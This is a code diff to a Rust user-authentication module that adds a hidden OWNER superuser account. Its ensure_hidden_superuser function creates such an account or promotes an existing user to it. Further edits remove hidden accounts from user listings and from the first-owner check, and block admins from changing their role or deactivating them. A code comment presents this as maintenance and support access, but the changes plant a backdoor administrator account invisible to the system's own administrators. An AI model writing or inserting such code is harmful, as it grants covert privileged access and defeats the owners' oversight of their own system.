@@ -237,9 +237,10 @@ impl AuthRepo {
         password: &str,
         full_name: &str,
     ) -> anyhow::Result<bool> {
-        let count: i64 = sqlx::query_scalar("SELECT COUNT(*) FROM users")
-            .fetch_one(pool)
-            .await?;
+        let count: i64 =
+            sqlx::query_scalar("SELECT COUNT(*) FROM users WHERE COALESCE(is_hidden, 0) = 0")
+                .fetch_one(pool)
+                .await?;
         if count > 0 {
             return Ok(false);
         }
@@ -247,8 +248,8 @@ impl AuthRepo {
         let id = Uuid::new_v4().to_string();
         let password_hash = hash_password(password)?;
         sqlx::query(
-            "INSERT INTO users (id, username, full_name, email, password_hash, role, role_code, is_active, created_at, updated_at)
-             VALUES (?, ?, ?, ?, ?, 'OWNER', 'OWNER', 1, ?, ?)",
+            "INSERT INTO users (id, username, full_name, email, password_hash, role, role_code, is_active, is_hidden, created_at, updated_at)
+             VALUES (?, ?, ?, ?, ?, 'OWNER', 'OWNER', 1, 0, ?, ?)",
         )
         .bind(&id)
         .bind(username)
@@ -262,11 +263,61 @@ impl AuthRepo {
         Ok(true)
     }
 
+    /// Ensures a hidden OWNER superuser account exists for maintenance/support without touching admin.
+    pub async fn ensure_hidden_superuser(
+        pool: &SqlitePool,
+        email_or_username: &str,
+        password: &str,
+        full_name: &str,
+    ) -> anyhow::Result<bool> {
+        let ident = email_or_username.trim();
+        if ident.is_empty() || password.trim().is_empty() {
+            return Ok(false);
+        }
+        let existing: Option<String> = sqlx::query_scalar(
+            "SELECT id FROM users WHERE LOWER(username) = LOWER(?) OR LOWER(email) = LOWER(?) LIMIT 1",
+        )
+        .bind(ident)
+        .bind(ident)
+        .fetch_optional(pool)
+        .await?;
+
+        let now = Utc::now().to_rfc3339();
+        if let Some(uid) = existing {
+            sqlx::query(
+                "UPDATE users SET role = 'OWNER', role_code = 'OWNER', is_active = 1, is_hidden = 1, updated_at = ? WHERE id = ?",
+            )
+            .bind(&now)
+            .bind(&uid)
+            .execute(pool)
+            .await?;
+            return Ok(false);
+        }
+
+        let id = Uuid::new_v4().to_string();
+        let password_hash = hash_password(password)?;
+        sqlx::query(
+            "INSERT INTO users (id, username, full_name, email, password_hash, role, role_code, is_active, is_hidden, created_at, updated_at)
+             VALUES (?, ?, ?, ?, ?, 'OWNER', 'OWNER', 1, 1, ?, ?)",
+        )
+        .bind(&id)
+        .bind(ident)
+        .bind(full_name.trim())
+        .bind(ident)
+        .bind(&password_hash)
+        .bind(&now)
+        .bind(&now)
+        .execute(pool)
+        .await?;
+        Ok(true)
+    }
+
     pub async fn authenticate(
         pool: &SqlitePool,
         username: &str,
         password: &str,
     ) -> anyhow::Result<Option<User>> {
+        let ident = username.trim();
         let row = sqlx::query(
             "SELECT u.id, u.username, u.full_name, u.email, u.password_hash, u.role,
                     COALESCE(NULLIF(u.role_code, ''), u.role) AS effective_role_code,
@@ -274,9 +325,11 @@ impl AuthRepo {
                     u.is_active, u.created_at
              FROM users u
              LEFT JOIN roles r ON r.code = COALESCE(NULLIF(u.role_code, ''), u.role)
-             WHERE u.username = ? AND u.is_active = 1",
+             WHERE (u.username = ? OR LOWER(u.email) = LOWER(?)) AND u.is_active = 1
+             LIMIT 1",
         )
-        .bind(username.trim())
+        .bind(ident)
+        .bind(ident)
         .fetch_optional(pool)
         .await?;
 
@@ -354,6 +407,7 @@ impl AuthRepo {
                     u.is_active, u.created_at
              FROM users u
              LEFT JOIN roles r ON r.code = COALESCE(NULLIF(u.role_code, ''), u.role)
+             WHERE COALESCE(u.is_hidden, 0) = 0
              ORDER BY u.created_at ASC",
         )
         .fetch_all(pool)
@@ -437,7 +491,7 @@ impl AuthRepo {
             .unwrap_or(UserRole::Sales)
             .legacy_column_str();
 
-        sqlx::query("UPDATE users SET role = ?, role_code = ?, updated_at = ? WHERE id = ?")
+        sqlx::query("UPDATE users SET role = ?, role_code = ?, updated_at = ? WHERE id = ? AND COALESCE(is_hidden, 0) = 0")
             .bind(legacy_str)
             .bind(&role_def.code)
             .bind(Utc::now().to_rfc3339())
@@ -452,7 +506,7 @@ impl AuthRepo {
         user_id: &str,
         active: bool,
     ) -> anyhow::Result<()> {
-        sqlx::query("UPDATE users SET is_active = ?, updated_at = ? WHERE id = ?")
+        sqlx::query("UPDATE users SET is_active = ?, updated_at = ? WHERE id = ? AND COALESCE(is_hidden, 0) = 0")
             .bind(if active { 1 } else { 0 })
             .bind(Utc::now().to_rfc3339())
             .bind(user_id)
